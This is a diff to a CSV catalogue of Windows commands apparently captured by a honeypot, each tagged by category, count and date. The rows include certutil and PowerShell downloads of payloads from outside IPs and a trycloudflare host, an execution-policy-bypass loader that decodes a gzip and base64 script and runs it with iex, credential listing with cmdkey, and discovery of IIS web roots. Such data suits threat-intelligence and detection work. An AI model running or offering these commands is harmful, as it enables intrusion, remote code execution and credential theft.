@@ -132,6 +132,9 @@ powershell -NoProfile -Command echo NMSgjqza,other,3,1,2026-12-17,2026-12-17,llm
 (certutil -urlcache -split -f http://103.235.75.153:18080/r.ps1 C:\ProgramData\r.ps1) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,download,2,1,2026-12-19,2026-12-19,canned
 (certutil -urlcache -split -f http://103.235.75.153:18080/s4w.ps1 %TEMP%\s4w.ps1 & ping -n 2 <honeypot> >nul & powershell -NoP -ExecutionPolicy Bypass -File %TEMP%\s4w.ps1 s4r.ps1) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,download,2,1,2026-12-20,2026-12-20,canned
 (certutil -urlcache -split -f http://103.235.75.153:18080/s4w.ps1 %TEMP%\s4w.ps1) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,download,2,2,2026-12-20,2026-12-20,canned
+"(chcp 65001>nul & %windir%\system32\inetsrv\appcmd.exe list vdir & echo ===NETFX=== & reg query ""HKLM\SOFTWARE\Microsoft\NET Framework Setup\NDP\v4\Full"" /v Release) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",discovery,2,1,2026-12-21,2026-12-21,canned
+"(chcp 65001>nul & echo ===DIRS=== & dir /b /ad ""C:\inetpub\wwwroot"" & echo ===FILES=== & dir /b /a-d ""C:\inetpub\wwwroot"") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",discovery,2,1,2026-12-21,2026-12-21,canned
+"(chcp 65001>nul & for %D in (C D E F) do @if exist %D:\ (echo ===DRIVE:%D=== & dir /b /ad %D:\ 2>&1 & for %P in (wwwroot www web sites site httpdocs htdocs inetpub) do @if exist ""%D:\%P"" (echo ===PARENT:%D:\%P=== & dir /b /ad ""%D:\%P"" 2>&1))) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",discovery,2,1,2026-12-21,2026-12-21,canned
 (cmdkey /list) > %TEMP%\026 2> %TEMP%\026e & echo NEMESIIS-END>>%TEMP%\o,other,2,1,2026-12-17,2026-12-17,canned
 (cmdkey /list) > %TEMP%\07t 2> %TEMP%\07te & echo NEMESIIS-END>>%TEMP%\o,other,2,1,2026-12-18,2026-12-18,canned
 (cmdkey /list) > %TEMP%\0do 2> %TEMP%\0doe & echo NEMESIIS-END>>%TEMP%\o,other,2,1,2026-12-17,2026-12-17,canned
@@ -4373,13 +4376,17 @@ powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8Aa
 %TEMP%\w0587f.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w19c82.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w1bf82.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\w1d21b.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w20bb9.cmd,other,1,1,2026-12-20,2026-12-20,canned
 %TEMP%\w23ba4.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w259bc.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w26395.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\w2c7aa.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w37229.cmd,other,1,1,2026-12-20,2026-12-20,canned
 %TEMP%\w3f11e.cmd,other,1,1,2026-12-20,2026-12-20,llm
+%TEMP%\w4e8da.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w59a01.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\w5ab8c.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w65a48.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w6974a.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w6b12a.cmd,other,1,1,2026-12-20,2026-12-20,llm
@@ -4400,6 +4407,7 @@ powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8Aa
 %TEMP%\wc0d1f.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wc11af.cmd,other,1,1,2026-12-18,2026-12-18,canned
 %TEMP%\wc358b.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\wc44ef.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wc5b72.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wc8759.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wcca16.cmd,other,1,1,2026-12-21,2026-12-21,llm
@@ -4407,6 +4415,7 @@ powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8Aa
 %TEMP%\wd4080.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wd5983.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wd79d6.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\wd807a.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wdaff9.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\we7ab9.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wf41e1.cmd,other,1,1,2026-12-21,2026-12-21,llm
@@ -4421,9 +4430,6 @@ powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8Aa
 "(C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -Command ""Invoke-WebRequest -Uri 'http://151.245.112.59:36289/mvqwxe' -OutFile 'C:\Windows\Temp\GnKXWU.dll' -UseBasicParsing"") > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o",download,1,1,2026-12-15,2026-12-15,canned
 (c:\windows\temp\1c.exe) > %TEMP%\o 2> %TEMP%\e & echo END>>%TEMP%\o,other,1,1,2026-12-21,2026-12-21,canned
 (certutil -f -split -urlcache https://bright-millennium-observations-summaries.trycloudflare.com/update.exe c:\windows\temp\1c.exe) > %TEMP%\o 2> %TEMP%\e & echo END>>%TEMP%\o,download,1,1,2026-12-21,2026-12-21,canned
-"(chcp 65001>nul & %windir%\system32\inetsrv\appcmd.exe list vdir & echo ===NETFX=== & reg query ""HKLM\SOFTWARE\Microsoft\NET Framework Setup\NDP\v4\Full"" /v Release) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",discovery,1,1,2026-12-21,2026-12-21,canned
-"(chcp 65001>nul & echo ===DIRS=== & dir /b /ad ""C:\inetpub\wwwroot"" & echo ===FILES=== & dir /b /a-d ""C:\inetpub\wwwroot"") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",discovery,1,1,2026-12-21,2026-12-21,canned
-"(chcp 65001>nul & for %D in (C D E F) do @if exist %D:\ (echo ===DRIVE:%D=== & dir /b /ad %D:\ 2>&1 & for %P in (wwwroot www web sites site httpdocs htdocs inetpub) do @if exist ""%D:\%P"" (echo ===PARENT:%D:\%P=== & dir /b /ad ""%D:\%P"" 2>&1))) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o",discovery,1,1,2026-12-21,2026-12-21,canned
 (cmd /c del /f /q %TEMP%\kh_o* %TEMP%\kh_e* %TEMP%\kh_b* 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>,other,1,1,2026-12-14,2026-12-14,canned
 "(cmd.exe /v:on /c ""echo 93e24f4e & set A=-NoP -NonI -EP Bypass -Command ""$b=[Convert]::FromBase64String('<base64 blob>');$m=New-Object IO.MemoryStream;$m.Write($b,0,$b.Length);$m.Position=0;$g=New-Object -TypeName IO.Compression.GZipStream -ArgumentList @($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object -TypeName IO.StreamReader -ArgumentList $g;$s=$r.ReadToEnd();$r.Close();$g.Close();$m.Close();iex $s"" & if exist ""%SystemRoot%\Sysnative\WindowsPowerShell\v1.0\powershell.exe"" (""%SystemRoot%\Sysnative\WindowsPowerShell\v1.0\powershell.exe"" !A! 2>&1) else if exist ""%SystemRoot%\System32\WindowsPowerShell\v1.0\powershell.exe"" (""%SystemRoot%\System32\WindowsPowerShell\v1.0\powershell.exe"" !A! 2>&1) else if exist ""%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe"" (""%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe"" !A! 2>&1) else echo 93e24f4e powershell-unavailable"") > ""%TEMP%\n5cfcb3a0.out"" 2>&1",discovery,1,1,2026-12-20,2026-12-20,canned
 (cmdkey /list) > %TEMP%\k6v 2> %TEMP%\k6ve & echo NEMESIIS-END>>%TEMP%\o,other,1,1,2026-12-19,2026-12-19,canned
